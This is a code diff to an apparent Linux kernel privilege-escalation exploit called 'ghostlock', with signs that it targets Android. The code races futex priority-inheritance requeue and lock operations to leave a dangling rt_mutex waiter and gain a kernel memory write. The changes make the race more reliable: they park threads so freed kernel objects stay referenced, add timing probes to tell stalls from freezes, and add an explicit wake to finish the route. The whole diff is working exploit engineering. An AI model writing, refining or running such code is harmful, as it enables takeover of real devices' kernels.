@@ -164,6 +164,13 @@ namespace ghostlock::race {
         support::futex_op(&race->chain_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
         while (!race->owner_chain_done.load())
             usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
+        if (race->park_after_route.load()) {
+            /* Parked walk: this thread's kernel stack holds the stamped
+             * rt_mutex_waiter the walk left referenced. It must never be
+             * freed or reused, so the thread stays here until reboot. */
+            pr_info("[route] waiter parked; kernel stack kept alive\n");
+            for (;;) pause();
+        }
         return nullptr;
     }
 
@@ -192,6 +199,13 @@ namespace ghostlock::race {
         race->owner_started.store(1);
         support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         race->owner_chain_done.store(1);
+        if (race->park_after_route.load()) {
+            /* Parked walk: never unlock the target futex -- the unlock walks the
+             * lock's waiter tree, whose node is the dead walk waiter (the
+             * device-freeze path the reference driver avoids). */
+            pr_info("[route] owner parked holding the target futex\n");
+            for (;;) pause();
+        }
         /* Poll the stop at the profile's interval: the join waits out this loop,
          * and sleep(1) put up to ~1 s on every native write. */
         while (!race->owner_stop.load())
@@ -311,7 +325,18 @@ namespace ghostlock::race {
                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
                                             ? (calls_this_seq % 19) + 1
                                             : kernel::PSELECT_CONSUMER_NICE;
+                    struct timespec pulse_t0{};
+                    struct timespec pulse_t1{};
+                    SYSCHK(clock_gettime(CLOCK_MONOTONIC, &pulse_t0));
                     long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
+                    SYSCHK(clock_gettime(CLOCK_MONOTONIC, &pulse_t1));
+                    /* Pulse evidence: a pulse that never returns is the freeze
+                     * (the walk holds rq locks); the timing separates a stalled
+                     * sched_setattr from a pselect that does not come back. */
+                    pr_info("pulse tid=%d nice=%d ret=%ld errno=%d us=%lld\n", tid,
+                            consumer_nice, sched_ret, errno,
+                            static_cast<long long>(pulse_t1.tv_sec - pulse_t0.tv_sec) * 1000000LL +
+                                    static_cast<long long>(pulse_t1.tv_nsec - pulse_t0.tv_nsec) / 1000LL);
                     /* This fallback enters futex_lock_pi, and a timeout there runs
                      * rt_mutex_cleanup_proxy_lock -> rt_mutex_adjust_prio_chain on
                      * this task -- a walk that dereferences task->pi_blocked_on,
@@ -327,13 +352,20 @@ namespace ghostlock::race {
                         struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
                         long fret = support::futex_op(
                             &race->target_futex, FUTEX_LOCK_PI, 0, &ft, nullptr, 0);
+                        pr_info("pulse fallback futex ret=%ld errno=%d\n", fret, errno);
                         if (fret == 0) {
                             support::futex_op(
                                 &race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
                             sched_ret = 0;
                         }
                     }
-                    if (sched_ret == 0) race->consumer_success.fetch_add(1);
+                    if (sched_ret == 0) {
+                        race->consumer_success.fetch_add(1);
+                        /* wake_on_pulse: the walk has run; close the pselect
+                         * window now instead of letting it sleep to its
+                         * timeout (the reference driver's arm). */
+                        support::route_wake_pselect();
+                    }
                     race->consumer_inflight.store(0);
                     calls_this_seq++;
                     if (static_cast<uint32_t>(calls_this_seq) >=
@@ -381,11 +413,19 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
         return route_status;
     }
     errno = 0;
+    pr_info("[route] requeue firing\n");
     long rq = support::futex_op(&wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
                                 reinterpret_cast<void *>(1),
                                 &target_futex, 0);
     pr_info("[route] CMP_REQUEUE_PI ret=%ld errno=%d; waiting route_done\n",
             rq, errno);
+    /* The waiter is still queued on wait_futex (the EDEADLK dance leaves it
+     * there; a successful requeue moved it, so this is a no-op then). Nudge it
+     * explicitly: the route must not depend on the waiter's own timeout wake,
+     * which was observed never to arrive (the requeue freeze). The early-wake
+     * path unqueues it in handle_early_requeue_pi_wakeup() and returns a clean
+     * -EWOULDBLOCK, leaving the dangling pi_blocked_on the write needs. */
+    support::futex_op(&wait_futex, FUTEX_WAKE, 1, nullptr, nullptr, 0);
     /* TODO(pi-timeout-01): This wait has no deadline. A route that stalls in
      * the race window (observed when the Shizuku log pipe applied
      * backpressure) parks the process forever and the corrupted PI chain is
@@ -420,6 +460,11 @@ namespace ghostlock::race {
     Status run_main_route_threads(const memory::WriteRequest &request) {
         reset_main_route_state();
         pr_info("[route] creating waiter/owner/consumer\n");
+        /* Parked walk: the caller (a forked child) keeps this process alive
+         * forever, so the teardown that frees the waiter's kernel stack must
+         * not run. The workers read the flag after the route reports. */
+        const bool park = support::parked_walk_armed();
+        session::g_exploit_session.race.park_after_route.store(park ? 1 : 0);
         int32_t error = session::g_exploit_session.race.start_threads(
             waiter_thread, owner_thread, consumer_thread, &request);
         if (error) {
@@ -437,6 +482,16 @@ namespace ghostlock::race {
             return 0;
         }
         route::RouteStatus status = session::g_exploit_session.race.run();
+        if (park) {
+            /* No request_stop()/join(): the owner keeps the target futex and
+             * the waiter thread parks on its kernel stack. Only the consumer
+             * is asked to leave its spin loop. */
+            session::g_exploit_session.race.consumer_go.store(0);
+            session::g_exploit_session.race.consumer_stop.store(1);
+            pr_info("[route] parked after route status=%d clean=%d/%d\n",
+                    status.code, status.userspace_clean, status.kernel_disarmed);
+            return status.code == route::ROUTE_OK;
+        }
         if (status.code == route::ROUTE_DIRTY_FAILURE) {
             support::fail_stop_dirty_race("route_done deadline", status.error_number);
         }
